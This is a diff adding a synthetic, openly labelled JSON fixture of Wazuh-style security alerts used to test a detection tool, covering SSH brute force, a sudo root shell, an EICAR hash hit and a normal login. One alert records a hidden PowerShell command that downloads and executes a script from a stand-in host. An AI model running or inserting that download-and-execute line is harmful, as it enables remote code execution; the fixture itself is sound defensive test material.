@@ -1,0 +1,202 @@
+{
+  "_label": "SYNTHETIC DEMO ALERTS. Hand-written Wazuh-style JSON for testing AegisAI. Not real telemetry. IPs/domains are reserved documentation ranges; the 'malware' file is the harmless EICAR antivirus test string.",
+  "scenarios": {
+    "ssh_brute_force": {
+      "timestamp": "2026-11-22T09:15:30.123+0000",
+      "rule": {
+        "level": 10,
+        "description": "sshd: brute force trying to get access to the system. Authentication failed.",
+        "id": "5763",
+        "mitre": {
+          "id": [
+            "T1110"
+          ],
+          "tactic": [
+            "Credential Access"
+          ],
+          "technique": [
+            "Brute Force"
+          ]
+        },
+        "firedtimes": 8,
+        "mail": false,
+        "groups": [
+          "syslog",
+          "sshd",
+          "authentication_failures"
+        ]
+      },
+      "agent": {
+        "id": "001",
+        "name": "web-server-01",
+        "ip": "10.0.1.15"
+      },
+      "manager": {
+        "name": "wazuh-manager"
+      },
+      "id": "1763803530.4581234",
+      "full_log": "Nov 22 09:15:29 web-server-01 sshd[2211]: Failed password for root from 203.0.113.45 port 51234 ssh2",
+      "decoder": {
+        "name": "sshd"
+      },
+      "data": {
+        "srcip": "203.0.113.45",
+        "srcport": "51234",
+        "srcuser": "root"
+      },
+      "location": "/var/log/auth.log"
+    },
+    "suspicious_powershell": {
+      "timestamp": "2026-11-22T09:42:10.512+0000",
+      "rule": {
+        "level": 12,
+        "description": "Suspicious PowerShell execution: hidden window with execution-policy bypass and remote download",
+        "id": "100150",
+        "groups": [
+          "windows",
+          "sysmon",
+          "powershell",
+          "suspicious_process"
+        ],
+        "firedtimes": 1
+      },
+      "agent": {
+        "id": "004",
+        "name": "WIN-FIN-PC07",
+        "ip": "10.0.2.37"
+      },
+      "manager": {
+        "name": "wazuh-manager"
+      },
+      "id": "1763805730.7712001",
+      "decoder": {
+        "name": "windows_eventchannel"
+      },
+      "data": {
+        "win": {
+          "system": {
+            "eventID": "1",
+            "computer": "WIN-FIN-PC07",
+            "providerName": "Microsoft-Windows-Sysmon"
+          },
+          "eventdata": {
+            "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "commandLine": "powershell.exe -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -Command \"IEX (New-Object Net.WebClient).DownloadString('http://payload.example.net/stage2.ps1')\"",
+            "parentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+            "user": "CORP\\jdoe"
+          }
+        }
+      },
+      "location": "EventChannel"
+    },
+    "malware_file_hash": {
+      "timestamp": "2026-11-22T10:03:44.904+0000",
+      "rule": {
+        "level": 12,
+        "description": "VirusTotal: Alert - /home/ubuntu/Downloads/eicar.com - 5 engines detected this file",
+        "id": "87105",
+        "groups": [
+          "virustotal"
+        ],
+        "firedtimes": 1
+      },
+      "agent": {
+        "id": "003",
+        "name": "ubuntu-dev-02",
+        "ip": "10.0.3.21"
+      },
+      "manager": {
+        "name": "wazuh-manager"
+      },
+      "id": "1763806224.1029384",
+      "decoder": {
+        "name": "json"
+      },
+      "data": {
+        "integration": "virustotal",
+        "virustotal": {
+          "found": "1",
+          "malicious": "1",
+          "positives": "5",
+          "total": "60",
+          "source": {
+            "file": "/home/ubuntu/Downloads/eicar.com",
+            "md5": "44d88612fea8a8f36de82e1278abb02f",
+            "sha1": "3395856ce81f2b7382dee72602f798b642f14140"
+          }
+        }
+      },
+      "syscheck": {
+        "path": "/home/ubuntu/Downloads/eicar.com",
+        "event": "added",
+        "sha256_after": "275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f"
+      },
+      "location": "virustotal"
+    },
+    "privilege_escalation": {
+      "timestamp": "2026-11-22T11:02:11.230+0000",
+      "rule": {
+        "level": 11,
+        "description": "Possible privilege escalation: non-admin user spawned a root shell via sudo",
+        "id": "100210",
+        "groups": [
+          "syslog",
+          "sudo",
+          "privilege_escalation"
+        ],
+        "firedtimes": 1
+      },
+      "agent": {
+        "id": "002",
+        "name": "app-db-01",
+        "ip": "10.0.1.40"
+      },
+      "manager": {
+        "name": "wazuh-manager"
+      },
+      "id": "1763809331.5521107",
+      "full_log": "Nov 22 11:02:11 app-db-01 sudo: deploy : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/bin/bash",
+      "decoder": {
+        "name": "sudo"
+      },
+      "data": {
+        "srcuser": "deploy",
+        "dstuser": "root",
+        "command": "/bin/bash",
+        "pwd": "/tmp"
+      },
+      "location": "/var/log/auth.log"
+    },
+    "normal_login": {
+      "timestamp": "2026-11-22T08:00:05.001+0000",
+      "rule": {
+        "level": 3,
+        "description": "PAM: Login session opened.",
+        "id": "5501",
+        "groups": [
+          "pam",
+          "syslog",
+          "authentication_success"
+        ],
+        "firedtimes": 2
+      },
+      "agent": {
+        "id": "002",
+        "name": "app-db-01",
+        "ip": "10.0.1.40"
+      },
+      "manager": {
+        "name": "wazuh-manager"
+      },
+      "id": "1763798405.3300121",
+      "full_log": "Nov 22 08:00:05 app-db-01 sshd[1020]: pam_unix(sshd:session): session opened for user alice by (uid=0)",
+      "decoder": {
+        "name": "pam"
+      },
+      "data": {
+        "dstuser": "alice"
+      },
+      "location": "/var/log/auth.log"
+    }
+  }
+}
